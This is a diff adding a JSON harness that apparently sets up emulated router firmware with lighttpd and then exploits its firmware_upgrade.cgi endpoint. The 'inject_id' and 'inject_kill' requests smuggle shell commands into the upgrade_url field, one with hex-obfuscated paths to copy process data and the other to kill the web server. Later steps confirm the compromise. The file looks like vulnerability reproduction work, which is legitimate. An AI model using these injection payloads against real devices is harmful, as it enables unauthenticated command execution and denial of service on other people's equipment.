@@ -1,0 +1,163 @@
+[
+ {
+  "label": "remount",
+  "cmd": "mount -o remount,rw / 2>&1; touch /cfgshm; ls -l /cfgshm"
+ },
+ {
+  "label": "helper_start",
+  "cmd": "/opt/_emu_helper > /tmp/helper.log 2>&1 &"
+ },
+ {
+  "label": "helper_wait",
+  "cmd": "sleep 3; cat /tmp/helper.log; ps | grep _emu_helper"
+ },
+ {
+  "label": "conf0",
+  "cmd": "echo 'server.modules = ( \"mod_cgi\", \"mod_setenv\", \"mod_usertrack\" )' > /tmp/lc.conf"
+ },
+ {
+  "label": "conf1",
+  "cmd": "echo 'server.tag = \"\"' >> /tmp/lc.conf"
+ },
+ {
+  "label": "conf2",
+  "cmd": "echo 'server.document-root = \"/home/web/\"' >> /tmp/lc.conf"
+ },
+ {
+  "label": "conf3",
+  "cmd": "echo 'server.errorlog = \"/tmp/lighttpd.log\"' >> /tmp/lc.conf"
+ },
+ {
+  "label": "conf4",
+  "cmd": "echo 'server.pid-file = \"/var/run/lighttpd.pid\"' >> /tmp/lc.conf"
+ },
+ {
+  "label": "conf5",
+  "cmd": "echo 'server.upload-dirs = ( \"/tmp\" )' >> /tmp/lc.conf"
+ },
+ {
+  "label": "conf6",
+  "cmd": "echo 'server.http-parseopt-host-strict = \"enable\"' >> /tmp/lc.conf"
+ },
+ {
+  "label": "conf7",
+  "cmd": "echo 'cgi.assign = ( \".cgi\" => \"\" )' >> /tmp/lc.conf"
+ },
+ {
+  "label": "conf8",
+  "cmd": "echo 'server.port = 80' >> /tmp/lc.conf"
+ },
+ {
+  "label": "start",
+  "cmd": "cd /tmp; /bin/lighttpd -f /tmp/lc.conf 2>&1; sleep 2"
+ },
+ {
+  "label": "quiet_console",
+  "cmd": "echo 4 > /proc/sys/kernel/printk 2>&1; cat /proc/sys/kernel/printk"
+ },
+ {
+  "label": "state",
+  "cmd": "ps | grep -E \"lighttpd|_emu\"; netstat -ltn 2>&1; cat /tmp/lighttpd.log 2>&1"
+ },
+ {
+  "label": "login_page",
+  "http": {
+   "method": "GET",
+   "path": "/login.html",
+   "headers": {
+    "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
+   }
+  }
+ },
+ {
+  "label": "pre_login_no_session",
+  "http": {
+   "method": "POST",
+   "path": "/api/firmware_upgrade.cgi",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded; charset=UTF-8",
+    "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
+   },
+   "body": "{\"system\":{\"firmware\":{\"upgrade_url\":\"tftp://1.2.3.4/x.bix\"}}}"
+  }
+ },
+ {
+  "label": "login_admin_admin",
+  "http": {
+   "method": "POST",
+   "path": "/api/login.cgi",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded; charset=UTF-8",
+    "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
+   },
+   "body": "{\"login\":{\"username\":\"admin\",\"password\":\"admin\",\"user_ip\":\"8.8.8.8\",\"sessid\":\"8825252\"}}"
+  }
+ },
+ {
+  "label": "login_wrong_password",
+  "http": {
+   "method": "POST",
+   "path": "/api/login.cgi",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded; charset=UTF-8",
+    "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
+   },
+   "body": "{\"login\":{\"username\":\"admin\",\"password\":\"wrongpass\",\"user_ip\":\"8.8.8.8\",\"sessid\":\"8825252\"}}"
+  }
+ },
+ {
+  "label": "inject_id",
+  "http": {
+   "method": "POST",
+   "path": "/api/firmware_upgrade.cgi",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded; charset=UTF-8",
+    "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
+    "Origin": "http://evil.example"
+   },
+   "body": "{\"system\":{\"firmware\":{\"upgrade_url\":\"tftp://1.2.3.4;busybox echo RCE-PROOF > $(busybox echo -e \\\"\\\\x2fdev\\\\x2fconsole\\\");busybox cat $(busybox echo -e \\\"\\\\x2fproc\\\\x2fself\\\\x2fstatus\\\") > $(busybox echo -e \\\"\\\\x2ftmp\\\\x2fs\\\");/x.bix\"}}}"
+  }
+ },
+ {
+  "label": "check_pwned",
+  "cmd": "ls -la /tmp/s; grep -E \"^(Name|Uid|Gid):\" /tmp/s; cat /tmp/apiLogin_info_webapi_192.168.0.2_1"
+ },
+ {
+  "label": "other_browser_class",
+  "http": {
+   "method": "POST",
+   "path": "/api/firmware_upgrade.cgi",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded; charset=UTF-8",
+    "User-Agent": "Mozilla/5.0 (X11; Linux x86_64; rv:121.0) Gecko/20100101 Firefox/121.0"
+   },
+   "body": "{\"system\":{\"firmware\":{\"upgrade_url\":\"tftp://1.2.3.4/x.bix\"}}}"
+  }
+ },
+ {
+  "label": "inject_kill",
+  "http": {
+   "method": "POST",
+   "path": "/api/firmware_upgrade.cgi",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded; charset=UTF-8",
+    "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
+   },
+   "body": "{\"system\":{\"firmware\":{\"upgrade_url\":\"tftp://1.2.3.4;busybox killall -9 lighttpd;/x.bix\"}}}"
+  }
+ },
+ {
+  "label": "after_kill",
+  "http": {
+   "method": "GET",
+   "path": "/login.html",
+   "headers": {
+    "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
+   }
+  }
+ },
+ {
+  "label": "final_state",
+  "cmd": "ps | grep -E \"lighttpd|_emu\"; ls -la /tmp/s"
+ }
+]
